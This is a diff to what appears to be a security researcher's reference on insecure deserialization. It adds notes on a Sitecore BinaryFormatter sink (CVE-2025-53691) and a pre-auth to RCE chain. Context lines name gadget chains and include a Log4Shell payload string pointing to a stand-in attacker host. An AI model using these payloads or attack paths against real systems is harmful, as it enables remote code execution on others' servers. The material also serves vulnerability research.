@@ -141,7 +141,7 @@ Insecure deserialization is almost always Critical — it leads directly to RCE 
 - **PHP Object Injection** — `unserialize()` / `__wakeup` / `__destruct` magic methods → arbitrary function invoke, file ops, RCE (Rockstar #210741)
 - **PHAR deserialization** — no `unserialize()` needed; any file op on `phar://` (file_exists, getimagesize, include) triggers metadata unserialize; embeddable in valid images (Concrete CMS #921288, #1063039)
 - **Python pickle** — `pickle.loads()` → `__reduce__` → `os.system()`; alive in LLM infra (vLLM CVE-2025-32444 over unauthenticated ZMQ)
-- **.NET BinaryFormatter / ViewState** — TypeConfuseDelegate gadget chain; `__VIEWSTATE` without MAC or with leaked machineKey → RCE (CVE-2019-18935, CVE-2020-0688)
+- **.NET BinaryFormatter / ViewState** — TypeConfuseDelegate gadget chain; `__VIEWSTATE` without MAC or with leaked machineKey → RCE (CVE-2019-18935, CVE-2020-0688). Non-ViewState .NET sinks: framework wrapper methods that call unrestricted BinaryFormatter on base64 strings — Sitecore `Convert.Base64ToObject` reachable via the `convertToRuntimeHtml` pipeline → `ConvertWebControls` iframe `{id}_inner` value attr → attacker base64 gadget (CVE-2025-53691, `hunt-rce` Chain 10). Grep decompiled frameworks for `Base64ToObject`/`BinaryFormatter` wrappers, not just ViewState handlers; route-removal "patches" leave the sink intact behind fewer doors.
 - **Ruby Marshal.load** — Gem::Installer/Gem::Requirement universal gadget → RCE
 - **Node.js** — node-serialize `unserialize()` eval-based RCE (`_$$ND_FUNC$$_` marker) (CVE-2017-5941)
 - **JNDI / Log4Shell** — `${jndi:ldap://attacker/a}` → class load → RCE (CVE-2021-44228)
@@ -359,6 +359,7 @@ Confirm code execution (command output in response) or OOB DNS/HTTP callback. Th
 - **CVE-2021-44228** — Log4Shell (Log4j2 JNDI lookup).
 - **CVE-2023-29017** — vm2 sandbox escape (Node).
 - **CVE-2025-32444** — vLLM Mooncake pickle RCE over unauthenticated ZeroMQ sockets, CVSS 10.0.
+- **CVE-2025-53691** — Sitecore XP post-auth RCE via unrestricted `Sitecore.Convert.Base64ToObject` BinaryFormatter deserialization; reached through the `convertToRuntimeHtml` pipeline `ConvertWebControls` iframe parser (base64 gadget in `{id}_inner` value attr), triggered from Content Editor FixHtml or the EditHtml→hdl→FixHtml HTTP path (watchTowr, WT-2025-0019). Related: CVE-2025-53693 (pre-auth HTML cache poisoning via reflection `AddToCache`) + CVE-2025-53694 (ItemService info disclosure / count oracle) compose into full pre-auth→RCE chain (`hunt-rce` Chain 10, `hunt-cache-poison`).
 
 ---
 
